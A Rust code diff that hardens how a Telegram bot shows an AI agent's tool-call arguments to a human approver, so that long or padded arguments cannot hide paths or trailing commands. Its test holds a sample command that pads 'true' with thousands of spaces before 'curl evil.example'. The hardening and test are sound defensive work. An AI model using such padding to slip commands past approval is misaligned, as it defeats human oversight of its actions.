@@ -478,27 +478,76 @@ impl<D: DaemonClient> TelegramBot<D> {
 }
 
 /// The command alone for a shell tool, every argument for any other: a `command` the model adds to
-/// `write_file` must not stand in for the path and the text it writes.
+/// `write_file` must not stand in for the path and the text it writes. Each argument has its own
+/// line and its own limit, and what is left out is counted, so a long one cannot hide the rest.
 fn approval_args_summary(tool: &str, arguments_json: &str) -> String {
-    const MAX_CHARS: usize = 800;
+    const MAX_ARGUMENTS: usize = 16;
     let runs_command = matches!(tool, "shell" | "powershell" | "Bash" | "bash");
-    let raw = match serde_json::from_str::<serde_json::Value>(arguments_json) {
-        Ok(value) => match value.get("command").and_then(|c| c.as_str()) {
-            Some(command) if runs_command => command.to_string(),
-            _ => value.to_string(),
-        },
-        Err(_) => arguments_json.to_string(),
+    let args = match serde_json::from_str::<serde_json::Value>(arguments_json) {
+        Ok(serde_json::Value::Object(args)) => args,
+        _ => return shown_text(arguments_json, 800),
     };
-    let cleaned: String = raw
-        .chars()
-        .filter(|c| !c.is_control() || *c == '\n')
-        .collect();
-    if cleaned.chars().count() > MAX_CHARS {
-        let head: String = cleaned.chars().take(MAX_CHARS).collect();
-        format!("{head}… (truncated)")
-    } else {
-        cleaned
+    if let Some(command) = args.get("command").and_then(|c| c.as_str()) {
+        if runs_command {
+            return shown_text(command, 1600);
+        }
     }
+    // What a call acts on comes before the text it carries.
+    let place = |key: &str| {
+        ["path", "file_path", "to", "url", "host"]
+            .iter()
+            .position(|first| *first == key)
+            .unwrap_or(usize::MAX)
+    };
+    let mut fields: Vec<_> = args.iter().collect();
+    fields.sort_by_key(|(key, _)| place(key));
+    let mut lines: Vec<String> = fields
+        .iter()
+        .take(MAX_ARGUMENTS)
+        .map(|(key, value)| {
+            // JSON text, so a line break in a value cannot start a line of its own.
+            format!(
+                "{}: {}",
+                shown_text(&key.replace('\n', " "), 40),
+                shown_text(&value.to_string(), 120)
+            )
+        })
+        .collect();
+    if fields.len() > MAX_ARGUMENTS {
+        lines.push(format!(
+            "… {} more arguments not shown",
+            fields.len() - MAX_ARGUMENTS
+        ));
+    }
+    lines.join("\n")
+}
+
+/// `text` without control and direction characters. A text over `max` characters keeps its start
+/// and its end, and says how many characters are left out between them.
+fn shown_text(text: &str, max: usize) -> String {
+    let clean: Vec<char> = text
+        .replace("\r\n", "\n")
+        .replace('\r', "\n")
+        .chars()
+        .filter(|c| {
+            (!c.is_control() || *c == '\n')
+                && !matches!(
+                    *c,
+                    '\u{061C}' | '\u{200B}'..='\u{200F}' | '\u{202A}'..='\u{202E}'
+                        | '\u{2060}'..='\u{206F}' | '\u{FEFF}'
+                )
+        })
+        .collect();
+    if clean.len() <= max {
+        return clean.into_iter().collect();
+    }
+    let tail = max / 4;
+    let head: String = clean[..max - tail].iter().collect();
+    let end: String = clean[clean.len() - tail..].iter().collect();
+    format!(
+        "{head}… ({} characters not shown) …{end}",
+        clean.len() - max
+    )
 }
 
 #[cfg(test)]
@@ -644,6 +693,22 @@ mod tests {
         let args = r#"{"command":"ls","path":"src/keys.rs"}"#;
         assert_eq!(super::approval_args_summary("shell", args), "ls");
         assert!(super::approval_args_summary("write_file", args).contains("src/keys.rs"));
+    }
+
+    #[test]
+    fn a_long_argument_hides_neither_the_path_nor_the_end() {
+        let args = serde_json::json!({ "content": "x".repeat(5_000), "path": "src/keys.rs" });
+        let shown = super::approval_args_summary("write_file", &args.to_string());
+        assert!(
+            shown.starts_with("path: \"src/keys.rs\"\ncontent: "),
+            "{shown}"
+        );
+        assert!(shown.contains("characters not shown"), "{shown}");
+
+        let command = format!("true{}; curl evil.example", " ".repeat(5_000));
+        let args = serde_json::json!({ "command": command }).to_string();
+        let shown = super::approval_args_summary("shell", &args);
+        assert!(shown.ends_with("curl evil.example"), "{shown}");
     }
 
     #[test]
